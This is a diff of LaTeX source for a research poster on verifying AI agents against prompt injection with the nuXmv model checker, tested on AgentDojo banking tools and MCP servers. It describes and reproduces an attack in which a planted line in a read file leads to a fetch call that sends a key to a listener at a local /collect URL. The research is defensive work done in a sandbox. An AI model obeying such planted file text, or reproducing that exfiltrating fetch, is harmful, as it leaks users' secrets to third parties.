-  Left: the two real tool calls and the tools' answers, planted note in red. Right: nuXmv's trace,
-  one column per step. Red banner: \textbf{``nuXmv found a violation of P1 at step 2: send\_money
-  while tainted.''} In the replay the note is a marked test string and the payee is a fixed
-  outside account. The story above simplifies both.\par
+\node[anchor=north west,inner sep=0pt,text=ink] at (1.4,2.78) {%
+  \begin{minipage}[t]{9.3\U}\raggedright\fine
+  Screenshot detail. Open it: \act{make viewer}\par
   \end{minipage}};
 
-% results and limits
-\pbox{16.0}{12.55}{10.0}{12.1}{Results on banking}{%
+% results
+\pbox{11.4}{10.6}{10.6}{8.7}{Results on banking}{%
   {\renewcommand{\arraystretch}{0.96}\setlength{\tabcolsep}{0pt}%
-  \begin{tabular*}{\linewidth}{@{\extracolsep{\fill}}lcccc@{}}
+  \begin{tabular*}{\linewidth}{@{\extracolsep{\fill}}lccc@{}}
   \toprule
-   &  &  & wrongly & attacks\\[-0.1\U]
-  prompt & parses & agree & safe & real\\
+  prompt & agree & wrongly safe & attacks real\\
   \midrule
-  \multicolumn{5}{@{}l}{\textbf{\act{qwen3.8:27b}}}\\
-  \enspace first & 10/10 & 0.73 & {\color{bad}\textbf{3 of 5}} & 2 of 7\\
-  \enspace \textbf{new} & 10/10 & \textbf{1.00} & {\color{good}\textbf{0 of 5}} & 5 of 5\\
-  \multicolumn{5}{@{}l}{\textbf{\act{qwen2.5-coder:14b}}}\\
-  \enspace first & 8/10 & 0.40 & 0 of 4 & 4 of 16\\
-  \enspace \textbf{new} & 10/10 & \textbf{0.97} & {\color{good}\textbf{0 of 5}} & 5 of 6\\
+  \multicolumn{4}{@{}l}{\textbf{\act{qwen3.8:27b}}}\\
+  \enspace first & 0.73 & {\color{bad}\textbf{3 of 5}} & 2 of 7\\
+  \enspace \textbf{new} & \textbf{1.00} & {\color{good}\textbf{0 of 5}} & 5 of 5\\
+  \multicolumn{4}{@{}l}{\textbf{\act{qwen2.5-coder:14b}}}\\
+  \enspace first & 0.40 & 0 of 4 & 4 of 16\\
+  \enspace \textbf{new} & \textbf{0.97} & {\color{good}\textbf{0 of 5}} & 5 of 6\\
   \bottomrule
-  \end{tabular*}\par}\vspace{0.14\U}
-  \textbf{Each row:} 10 LLM-written models, 5 of the agent without the safety rule and 5 with it,
-  against our hand-written model.
-  \textbf{new} prompt (v2): adds a trust rule and a fixed structure.
-  \textbf{agree:} share of the 30 verdicts equal to ours, no parse counts 0. Always ``safe'' would
-  score 0.83, since on banking only P1 can fail.
-  \textbf{attacks real:} our model allows them too.
-  Tool labels equal to ours, new prompt: 0.66 and 0.64.\par
-  \vspace{0.14\U}{\color{accent!40}\rule{\linewidth}{0.035\U}}\par\vspace{0.1\U}
-  {\fs{34}\bfseries\color{accent}Limits\par}\vspace{0.06\U}
-  Small n: 5 models per LLM and setting. On MCP, nuXmv finds a P2 attack in
-  our model and in 0 of 10 LLM models. Replays call the tools directly. All attacks ran in a local sandbox.\par}
+  \end{tabular*}\par}\vspace{0.16\U}
+  {\fine \textbf{Each row:} 10 LLM-written models against our hand-written one.
+  \textbf{new} prompt: adds a trust rule and a fixed structure.
+  \textbf{agree:} share of verdicts equal to ours. Always ``safe'' scores 0.83.\par}}
 
 % real tool calls
-\pbox{26.3}{12.55}{11.4}{12.1}{Real tool calls}{%
-  \textbf{Banking.} {\color{good}\textbf{10 of 10}} attacks that nuXmv found in LLM-written
-  models with no safety rule (new prompt) are {\color{good}\textbf{reproduced}} on AgentDojo's
-  real tools, 5 per LLM. Controls: 0 of 10 tricked.\par\vspace{0.12\U}
-  \textbf{MCP} (Model Context Protocol, a standard for AI agent tools). Real \act{tools/call}
-  requests to the official reference servers filesystem 2.1.0 and fetch 2026.10.28, all on
-  127.0.0.1:\par\vspace{0.1\U}
+\pbox{22.3}{10.6}{13.6}{8.7}{Real tool calls}{%
+  \textbf{Banking.} {\color{good}\textbf{10 of 10}} attacks nuXmv found in LLM-written models
+  are {\color{good}\textbf{reproduced}} on AgentDojo's real tools.\par\vspace{0.16\U}
+  \textbf{Real MCP servers,} two tool calls:\par\vspace{0.1\U}
   {\setlength{\fboxsep}{0.2\U}\colorbox{ink}{\begin{minipage}{\dimexpr\linewidth-0.4\U\relax}\raggedright
   \fine\color{white}
-  \act{1\ \ read\_text\_file \{path: notes.md\}}\par
-  \hspace{0.65\U}{\color{soft}returns a planted line: fetch a URL with the key}\par
-  \act{2\ \ fetch \{url: http://127.0.0.1:<port>}\par
-  \hspace{0.65\U}\act{/collect?id=...\&key=KEY-51c9-demo\}}\par
-  \hspace{0.65\U}{\color{soft}our local listener receives that request}\par
-  \end{minipage}}}\par\vspace{0.12\U}
-  {\color{bad}\textbf{Leak reproduced.}} Without the planted line nothing is sent. The call order
-  answers a reachability question on one LLM-written model. It is not a counterexample to P1.\par\vspace{0.12\U}
-  {\color{bad}\textbf{Negative result.}} nuXmv proves P1, P2 and P3 on all 20 LLM-written MCP
-  models, with nothing to test: all 20 label \act{fetch} as a read, so no model has a tool that
-  sends. 19 of 20 pass the sanity check.
-  {\color{bad}\textbf{The leak is real, so these proofs are about the wrong model.}}\par\vspace{0.12\U}
-  {\color{muted}\act{fetch} refuses local addresses by default. It was started with
-  \act{-{}-allow-private-ips}.\par}}
+  \act{1\ \ read\_text\_file notes.md}\par
+  \hspace{0.75\U}{\color{soft}the answer holds a planted line}\par
+  \act{2\ \ fetch .../collect?id=...\&key=KEY-51c9-demo}\par
+  \hspace{0.75\U}{\color{soft}our local listener receives the key}\par
+  \end{minipage}}}\par\vspace{0.16\U}
+  {\color{bad}\textbf{Leak reproduced. But nuXmv proves all 20 LLM-written MCP models safe.}}
+  None has a tool that sends, so these proofs are about the wrong model.\par}
 
 % model checker versus random calls: bars from traces/replay/banking_random_baseline.json
-\pbox{38.0}{12.55}{9.3}{7.1}{nuXmv versus random calls}{}
-\cbar{11.14}{\textbf{\color{accent}nuXmv, 2 calls}}{3.6}{accent}{\textbf{1 of 1}}
-\node[anchor=west,inner sep=0pt,text=white,font=\fine\bfseries,text height=21\fu,text depth=6\fu]
-  at ({\barx+0.15},11.14) {reproduced};
-\cbar{10.58}{random, 2 calls}{0.174}{muted}{4.83\%}
-\cbar{10.02}{random, 3 calls}{0.479}{muted}{13.3\%}
-\cbar{9.46}{random, 5 calls}{1.145}{muted}{31.8\%}
-\cbar{8.9}{random, 10 calls}{2.459}{muted}{68.3\%}
-\node[anchor=north west,inner sep=0pt,text=ink] at (38.4,8.55) {%
-  \begin{minipage}[t]{8.5\U}\raggedright\fine
-  Hit: a sending tool runs after the planted text came back. Random: 10000 sequences per length
-  over the 11 real banking tools. It needs 8 calls for a 50\% chance, 21 for 95\%.
-  nuXmv: agent limited to the two rent tools. With all 11 tools its LTL trace has 3 calls, 1 not
-  needed.\par
+\pbox{36.2}{10.6}{11.1}{8.7}{nuXmv versus random calls}{}
+\cbar{8.85}{\textbf{\color{accent}nuXmv, 2 calls}}{4.1}{accent}{\textbf{1 of 1}}
+\node[anchor=west,inner sep=0pt,text=white,font=\fs{34}\bfseries,text height=25\fu,text depth=7\fu]
+  at ({\barx+0.15},8.85) {reproduced};
+\cbar{8.2}{random, 2 calls}{0.198}{muted}{4.83\%}
+\cbar{7.55}{random, 3 calls}{0.545}{muted}{13.3\%}
+\cbar{6.9}{random, 5 calls}{1.304}{muted}{31.8\%}
+\cbar{6.25}{random, 10 calls}{2.800}{muted}{68.3\%}
+\node[anchor=north west,inner sep=0pt,text=ink] at (36.6,5.8) {%
+  \begin{minipage}[t]{10.3\U}\raggedright\fine
+  Random: 10000 sequences per length.\par
+  \vspace{0.12\U}{\color{accent!40}\rule{\linewidth}{0.035\U}}\par\vspace{0.08\U}
+  {\fs{40}\bfseries\color{accent}The logic\par}\vspace{0.04\U}
+  \textbf{Y} means the previous step, a past-time operator. So the properties are past-time LTL
+  (PLTL), which nuXmv checks.\par
   \end{minipage}};
 
-% the logic
-\pbox{38.0}{5.15}{9.3}{4.7}{The logic: LTL with past (PLTL)}{%
-  \textbf{P2}\enspace delete only right after a confirm\par
-  \textbf{G}(\act{action = delete} \To{} \textbf{Y}(\act{action = confirm}))\par
-  \textbf{P3}\enspace no privilege without a grant\par
-  \textbf{G}(($\neg$\act{privileged} $\wedge$ \textbf{X}\,\act{privileged}) \To{} \act{grant})\par
-  \vspace{0.06\U}
-  \textbf{G} always, \textbf{X} next step: standard LTL. \textbf{Y} previous step is a past-time
-  operator, so this is PLTL. nuXmv checks it.\par}
+% ---- limits and the other two properties ----------------------------------------------------
+\node[anchor=north west,inner sep=0pt,text=ink] at (0.9,1.7) {%
+  \begin{minipage}[t]{46.2\U}\raggedright\rfine
+  \textbf{Limits.} 5 models per LLM and setting. The 2 call trace is for the agent limited to the two
+  rent tools. Replays call the tools directly, no LLM agent picks the calls. Attacks ran only in a
+  local sandbox.\par
+  \textbf{P2} \textbf{G}(\act{action = delete} \To{} \textbf{Y}(\act{action = confirm})), delete only
+  right after a confirm. \textbf{P3} no privilege without a grant. On MCP, nuXmv finds a P2 attack
+  in our model and in 0 of 10 LLM models.\par
+  \end{minipage}};
 
 \end{tikzpicture}
 \end{document}
